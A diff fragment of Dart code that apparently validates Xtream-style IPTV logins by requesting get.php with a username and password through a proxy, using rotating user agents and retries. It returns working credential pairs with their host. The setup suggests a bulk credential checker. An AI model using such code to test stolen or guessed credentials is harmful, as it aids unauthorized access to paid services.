+    final dio = _getDio(proxy);
+    var base = server.trimRight().replaceAll(RegExp(r'/+$'), '');
+    if (base.endsWith('/c')) {
+      base = base.substring(0, base.length - 2);
+    }
+    if (!base.startsWith('http')) base = 'http://$base';
+
+    final url = '$base/get.php?username=${Uri.encodeComponent(user)}&password=${Uri.encodeComponent(pass)}&type=m3u_plus';
+    final headers = {'User-Agent': _randomUa(_xtreamUserAgents)};
+
+    final response = await _getWithRetry(dio, url, headers, baseTimeout: 10);
+    if (response == null) {
+      return {'valid': false, 'responseCode': 'Timeout'};
+    }
+    if (response.statusCode == 200 && response.data.toString().contains('#EXTM3U')) {
+      return {'valid': true, 'type': 'm3u', 'user': user, 'pass': pass, 'host': base, 'exp': 'N/A', 'live': 0, 'vod': 0, 'series': 0, 'responseCode': '200'};
+    }
+    return {'valid': false, 'responseCode': '${response.statusCode}'};
+  }
+}
